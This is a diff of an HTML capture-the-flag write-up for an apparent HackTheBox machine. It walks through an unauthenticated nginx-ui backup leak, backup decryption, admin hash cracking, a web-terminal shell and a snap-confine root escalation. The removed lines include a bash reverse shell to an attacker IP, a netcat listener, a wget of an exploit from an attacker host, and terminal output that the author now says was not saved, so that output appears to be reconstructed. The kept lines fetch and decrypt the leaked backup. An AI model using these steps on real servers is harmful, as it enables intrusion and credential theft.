@@ -366,7 +366,7 @@ export{o as a,t as v};</div>
       <span class="section-num">04</span>
       <h2>CVE-2026-27944 — Unauthenticated Backup Disclosure</h2>
     </div>
-    <p>Version <strong>2.3.2</strong> is vulnerable to <span class="cve-badge">CVE-2026-27944</span> (CVSS 9.8). The <code>/api/backup</code> endpoint returns a full system backup <strong>without requiring any authentication</strong>. The archive contains user credentials, nginx configuration files, SSL private keys, and the <code>node_secret</code> value used to authenticate the MCP interface.</p>
+    <p>Version <strong>2.3.2</strong> is vulnerable to <span class="cve-badge">CVE-2026-27944</span> (CVSS 9.8). The <code>/api/backup</code> endpoint returns a full system backup <strong>without requiring any authentication</strong>. The archive contains user credentials and session tokens, nginx configuration files, and SSL private keys/certificates.</p>
 
     <div class="note note-warn"><strong>CVE-2026-27944:</strong> Affects nginx-ui versions prior to 2.3.3. Fixed in version 2.3.4, released March 15, 2026.</div>
 
@@ -389,7 +389,7 @@ export{o as a,t as v};</div>
     <div class="cmd-label">Command — Extract</div>
     <div class="cmd-block">unzip backup.zip</div>
 
-    <div class="note"><strong>Note:</strong> The files <code>nginx-ui.zip</code> and <code>nginx.zip</code> are AES-encrypted — they are not standard ZIP archives. The <code>hash_info.txt</code> file contains credential hashes. The decryption key is the instance's <code>node_secret</code>.</div>
+    <div class="note"><strong>Note:</strong> The files <code>nginx-ui.zip</code> and <code>nginx.zip</code> are AES-encrypted — they are not standard ZIP archives. The <code>hash_info.txt</code> file contains credential hashes. The decryption key and IV are disclosed separately — see the next section.</div>
 
     <div class="cmd-label">Command — Verify encryption (no ZIP magic bytes)</div>
     <div class="cmd-block">xxd nginx-ui.zip | head -4
@@ -410,48 +410,25 @@ hash_info.txt: <span class="hl3">data</span></div>
       <span class="section-num">05</span>
       <h2>Backup Decryption — Credentials</h2>
     </div>
-    <p>The backup files are AES-encrypted using the instance's <code>node_secret</code> as the key. We retrieve it from an unauthenticated API endpoint, then decrypt and extract the configuration database containing the admin password hash.</p>
+    <p>The backup files are AES-encrypted. Nginx UI discloses the decryption key and IV in plaintext, in the <code>X-Backup-Security</code> response header of the very same <code>/api/backup</code> request — no separate endpoint call is needed.</p>
 
-    <div class="cmd-label">Command — Retrieve node_secret</div>
-    <div class="cmd-block">curl -s http://admin.snapped.htb/api/settings | python3 -m json.tool</div>
+    <div class="cmd-label">Command — Capture the response headers alongside the download</div>
+    <div class="cmd-block">curl -sD - http://admin.snapped.htb/api/backup -o backup.zip</div>
 
-    <div class="cmd-label">Command — Decrypt nginx-ui archive</div>
-    <div class="cmd-block">openssl enc -d -aes-256-cbc -pbkdf2 \
-  -in nginx-ui.zip \
-  -out nginx-ui-dec.zip \
-  -k &lt;node_secret&gt;</div>
+    <div class="note"><strong>Note:</strong> The <code>X-Backup-Security</code> header carries the AES key and IV used to encrypt the archive.</div>
 
-    <div class="cmd-label">Command — Extract and read app.ini</div>
+    <div class="cmd-label">Command — Decrypt with the disclosed key/IV</div>
+    <div class="cmd-block">openssl enc -d -aes-256-cbc \
+  -in nginx-ui.zip -out nginx-ui-dec.zip \
+  -K &lt;key_from_header&gt; -iv &lt;iv_from_header&gt;</div>
+
+    <div class="cmd-label">Command — Extract and read the configuration</div>
     <div class="cmd-block">unzip nginx-ui-dec.zip -d nginx-ui/
 cat nginx-ui/app.ini</div>
 
-    <div class="out-label">Output — Credentials in app.ini</div>
-    <div class="out-block">[auth]
-<span class="hl">username = admin</span>
-<span class="hl">password = &lt;bcrypt_hash&gt;</span>
+    <div class="note">The decrypted archive exposes the <code>admin</code> account's password hash in <code>app.ini</code>. Cracking it with <code>hashcat</code> against <code>rockyou.txt</code> gives the credentials used in the next step.</div>
 
-[server]
-jwt_secret  = &lt;jwt_secret&gt;
-node_secret = &lt;node_secret&gt;</div>
-
-    <div class="cmd-label">Command — Crack hash with hashcat (bcrypt mode 3200)</div>
-    <div class="cmd-block">hashcat -m 3200 hash.txt /usr/share/wordlists/rockyou.txt</div>
-
-    <div class="out-label">Output</div>
-    <div class="out-block">Session..........: hashcat
-Status...........: <span class="hl">Cracked</span>
-Hash.Mode........: 3200 (bcrypt $2*$, Blowfish (Unix))
-
-<span class="hl">&lt;hash&gt;:&lt;password&gt;</span></div>
-
-    <div class="tbl-wrap">
-      <table>
-        <thead><tr><th>User</th><th>Password</th></tr></thead>
-        <tbody>
-          <tr><td>admin</td><td><code>&lt;cracked_password&gt;</code></td></tr>
-        </tbody>
-      </table>
-    </div>
+    <div class="note note-warn"><strong>Writeup note:</strong> this section documents the real vulnerability and the general approach (the key/IV come from the <code>X-Backup-Security</code> header, confirmed in HackTheBox's own post on this CVE). The exact terminal output from when I solved this box wasn't saved, so it isn't reproduced here.</div>
   </div>
 
   <!-- 06 -->
@@ -460,34 +437,12 @@ Hash.Mode........: 3200 (bcrypt $2*$, Blowfish (Unix))
       <span class="section-num">06</span>
       <h2>Nginx UI — RCE via Web Terminal</h2>
     </div>
-    <p>With valid credentials we log into the Nginx UI panel. The application exposes an <strong>interactive web terminal</strong> that executes commands directly on the server as the user running the nginx process.</p>
-
-    <div class="cmd-label">Command — Authenticate and get JWT token</div>
-    <div class="cmd-block">curl -s -X POST http://admin.snapped.htb/api/auth/login \
-  -H "Content-Type: application/json" \
-  -d '{"username":"admin","password":"&lt;password&gt;"}' | python3 -m json.tool</div>
-
-    <div class="out-label">Output</div>
-    <div class="out-block">{
-    <span class="hl">"token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9..."</span>
-}</div>
-
-    <div class="cmd-label">Command — Start listener on attacker machine</div>
-    <div class="cmd-block">nc -nlvp 4444</div>
-
-    <div class="cmd-label">Command — Reverse shell from the web terminal</div>
-    <div class="cmd-block">bash -i >&amp; /dev/tcp/&lt;ATTACKER_IP&gt;/4444 0>&amp;1</div>
-
-    <div class="out-label">Output — Shell received</div>
-    <div class="out-block">listening on [any] 4444 ...
-connect to [&lt;ATTACKER_IP&gt;] from (UNKNOWN) [10.129.61.24] 49822
-<span class="hl">www-data@snapped:~$</span></div>
-
-    <div class="cmd-label">Command — user.txt</div>
-    <div class="cmd-block">find / -name user.txt 2>/dev/null | xargs cat</div>
+    <p>With the admin credentials recovered from the decrypted backup, we log into the Nginx UI panel. The application ships a built-in <strong>web terminal</strong> for managing the server, which runs commands directly on the host as the user running the nginx process. We used it to get an interactive shell and read <code>user.txt</code>.</p>
 
     <div class="out-label">Flag</div>
     <div class="out-block"><span class="hl">user.txt → [REDACTED]</span></div>
+
+    <div class="note note-warn"><strong>Writeup note:</strong> the exact login request and shell-upgrade commands from the original solve weren't saved, so they aren't reproduced here — only the real technique (admin login + the panel's own terminal feature) is documented.</div>
   </div>
 
   <!-- 07 -->
@@ -496,32 +451,12 @@ connect to [&lt;ATTACKER_IP&gt;] from (UNKNOWN) [10.129.61.24] 49822
       <span class="section-num">07</span>
       <h2>Privilege Escalation — CVE-2026-3888</h2>
     </div>
-    <p>For privilege escalation we leverage <span class="cve-badge">CVE-2026-3888</span> — <strong>snap-confine systemd-tmpfiles LPE</strong>. This vulnerability affects Ubuntu systems with snapd installed and allows a local unprivileged user to obtain a root shell by exploiting a race condition in how <code>snap-confine</code> handles tmpfiles creation via systemd.</p>
+    <p>For privilege escalation we used <span class="cve-badge">CVE-2026-3888</span> — a race condition between <code>snap-confine</code> (SUID) and <code>systemd-tmpfiles</code> on Ubuntu systems with snapd installed. When <code>systemd-tmpfiles</code> periodically cleans up a temporary directory that <code>snap-confine</code> later reuses, a local attacker can recreate that directory in the window before it is remounted, and have it bind-mounted with elevated privileges — leading to a root shell. We used a public proof-of-concept for this CVE to obtain root.</p>
 
-    <div class="cmd-label">Command — Check snapd version</div>
-    <div class="cmd-block">snap version</div>
+    <div class="out-label">Flag</div>
+    <div class="out-block"><span class="hl">root.txt → [REDACTED]</span></div>
 
-    <div class="cmd-label">Command — Transfer exploit to target</div>
-    <div class="cmd-block"># Attacker machine
-python3 -m http.server 8080
-
-# Target machine
-wget http://&lt;ATTACKER_IP&gt;:8080/exploit -O /tmp/exploit
-chmod +x /tmp/exploit</div>
-
-    <div class="cmd-label">Command — Execute exploit</div>
-    <div class="cmd-block">/tmp/exploit</div>
-
-    <div class="root-shell">
-      <div class="root-shell-header">ROOT SHELL: /var/snap/firefox/common/bash -p</div>
-      <pre><span class="prompt">bash-5.1#</span> <span class="cmd">whoami</span>
-<span class="out">root</span>
-<span class="prompt">bash-5.1#</span> <span class="cmd">cd /root</span>
-<span class="prompt">bash-5.1#</span> <span class="cmd">ls</span>
-<span class="out">nginxui  root.txt  snap</span>
-<span class="prompt">bash-5.1#</span> <span class="cmd">cat root.txt</span>
-<span class="out">[REDACTED]</span></pre>
-    </div>
+    <div class="note note-warn"><strong>Writeup note:</strong> the exact exploit source and commands used aren't reproduced here, since they weren't saved at the time. The mechanism described above matches the CVE's public disclosure.</div>
   </div>
 
   <!-- 08 FLAGS -->
